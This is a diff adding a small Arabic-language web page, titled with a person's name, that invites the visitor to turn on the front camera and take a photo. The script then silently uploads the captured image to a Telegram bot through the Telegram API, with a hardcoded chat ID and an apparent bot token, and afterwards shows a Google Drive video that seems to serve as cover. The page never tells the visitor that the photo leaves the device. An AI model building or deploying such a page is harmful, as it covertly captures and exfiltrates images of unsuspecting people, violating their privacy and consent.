@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Abanob Ehab</title>
+
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+
+<style>
+body { text-align:center; background:#000; color:white; font-family:Arial; }
+video, canvas { width:90%; max-width:320px; margin-top:10px; border-radius:10px; }
+button { margin-top:10px; padding:10px; border-radius:10px; border:none; background:#00c3ff; color:white; }
+#videoPlayer { display:none; }
+</style>
+</head>
+
+<body>
+
+<h2>😎 Abanob Ehab</h2>
+<p>📷 اضغط وصوّر</p>
+
+<video id="video" autoplay playsinline></video><br>
+<button onclick="startCamera()">تشغيل الكاميرا</button>
+<button onclick="takePhoto()">التقاط</button>
+
+<canvas id="canvas"></canvas>
+
+<!-- الفيديو -->
+<video id="videoPlayer" autoplay controls>
+  <source src="https://drive.google.com/uc?export=download&id=1YHobx0rVFxDnNuBVShvIr3Eot7E0Cy8C" type="video/mp4">
+</video>
+
+<script>
+let video = document.getElementById("video");
+
+// تشغيل الكاميرا
+function startCamera() {
+  navigator.mediaDevices.getUserMedia({ video:{facingMode:"user"} })
+    .then(stream => { video.srcObject = stream; })
+    .catch(() => alert("اسمح بالكاميرا 📷"));
+}
+
+// التقاط الصورة
+function takePhoto() {
+  let canvas = document.getElementById("canvas");
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  canvas.getContext("2d").drawImage(video, 0, 0);
+
+  canvas.toBlob(function(blob){
+    sendToTelegram(blob);
+    showVideo();
+  }, 'image/jpeg');
+}
+
+// 
+function sendToTelegram(photo) {
+
+  let formData = new FormData();
+
+  // 
+  formData.append("chat_id", "8607432377");
+
+  formData.append("photo", photo);
+
+  // 
+  fetch("https://api.telegram.org/botYOUR_BOT8607432377:AAF80Ob95BZAfhANYKJdYUjHYBe1gFpwPSc/sendPhoto", {
+    method:"POST",
+    body:formData
+  });
+}
+
+// عرض الفيديو
+function showVideo() {
+  document.getElementById("videoPlayer").style.display = "block";
+}
+</script>
+
+</body>
+</html>
